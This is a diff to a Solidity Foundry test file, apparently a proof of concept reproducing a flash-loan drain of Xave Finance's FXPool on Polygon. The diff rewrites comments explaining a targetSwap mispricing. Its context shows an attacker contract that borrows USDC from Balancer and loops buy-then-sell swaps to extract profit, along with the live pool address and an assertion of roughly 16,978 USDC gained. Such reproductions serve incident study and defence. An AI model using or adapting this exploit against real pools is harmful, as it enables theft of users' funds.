@@ -6,14 +6,14 @@ import {IERC20} from "forge-std/interfaces/IERC20.sol";
 
 // Xave Finance FXPool swap-pricing drain PoC (Polygon, 2026-12-07). Offline suite.
 //
-// Xave's FXPool is a DFX-style AMM: each swap leg is priced from the pool's instant token balances
-// combined with a Chainlink parity reference, and the pool exposes two entry points, originSwap
-// (exact amount in) and targetSwap (exact amount out). The two prices are not kept mutually
-// consistent: there is no bid/ask spread check and no deviation/TWAP guard tying one direction to
-// the other. On the live pre-exploit pool state a targetSwap that BUYS the non-USDC token costs
-// about 92.9% of what an originSwap SELLING the same amount back pays out, so a buy-then-sell round
-// trip on the one pool nets a positive USDC spread. The attacker flash-loans USDC from the Balancer
-// V2 Vault, loops the round trip so each pass skims the spread, repays the loan, and keeps the USDC.
+// Xave's FXPool is a DFX-style AMM with two entry points, originSwap (exact amount in) and
+// targetSwap (exact amount out). Both run in the Swaps library the pool delegatecalls and use the
+// same curve and the same Chainlink rate. When USDC pays, targetSwap runs the curve on the number
+// of tokens bought instead of their USD value. On the live pre-exploit pool state a targetSwap
+// that BUYS the non-USDC token costs about 92.9% of the tokens' oracle value, while an originSwap
+// SELLING the same amount back pays about 99.9% of it, so a buy-then-sell round trip on the one
+// pool gains USDC. The attacker flash-loans USDC from the Balancer V2 Vault, loops the round trip,
+// repays the loan, and keeps the USDC.
 //
 // Incident A - HLP / tagPHP-USDC pool (this PoC):
 //   Vulnerable pool : 0x6156f030B877344470BAC075a708d7E27602cc17  (PHP 18 dec / USDC 6 dec)
@@ -84,10 +84,10 @@ contract XaveFinanceFXPool_exp is Test {
         assertApproxEqRel(profit, 16_978e6, 0.01e18, "Incident A profit should be ~16,978 USDC");
     }
 
-    // Negative control: the SAME pool, but a price-CONSISTENT round trip that buys PHP with originSwap
-    // (exact-in) and sells it straight back with originSwap, so both legs use the SAME pricing
-    // direction. With no targetSwap/originSwap mismatch to skim, the round trip only pays the pool's
-    // fee and curvature and cannot profit. This isolates the cross-direction pricing inconsistency as
+    // Negative control: the SAME pool, but a round trip that does not use targetSwap: it buys PHP
+    // with originSwap (exact-in) and sells it straight back with originSwap, so both legs value
+    // their input in USD. Without the mispriced targetSwap leg, the round trip only pays the pool's
+    // fee and curvature and cannot profit. This isolates the targetSwap mispricing as
     // the sole source of the attacker's gain. Cheat-OK: the capital is dealt instead of flash-borrowed
     // because the benign path has nothing to repay with.
     function testControl_ConsistentRoundTripNoProfit() public {
@@ -110,8 +110,8 @@ contract XaveFinanceFXPool_exp is Test {
 }
 
 // Named attacker contract. Borrows USDC from the Balancer V2 Vault and, inside the flash-loan
-// callback, loops the buy-then-sell round trip on the one FXPool to skim the origin/target pricing
-// spread each pass. Every swap is a typed call to the pool's real originSwap/targetSwap; the only
+// callback, loops the buy-then-sell round trip on the one FXPool to collect the difference between
+// the underpriced targetSwap buy and the originSwap sale each pass. Every swap is a typed call to the pool's real originSwap/targetSwap; the only
 // USDC that enters is the flash loan, which is repaid in full before the callback returns.
 contract XaveExploit {
     IERC20 internal constant USDC = IERC20(0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174);
@@ -154,7 +154,7 @@ contract XaveExploit {
         for (uint256 i = 0; i < loops; i++) {
             // Buy exactly `loopTarget` of the other token, paying USDC at the targetSwap price.
             IFXPool(pool).targetSwap(address(USDC), other, type(uint256).max, loopTarget, dl);
-            // Sell it straight back for USDC at the higher originSwap price - the spread is the profit.
+            // Sell it straight back for USDC at the originSwap price (~99.9% of oracle value) - the difference is the profit.
             IFXPool(pool).originSwap(other, address(USDC), loopTarget - 1, 0, dl);
         }
 
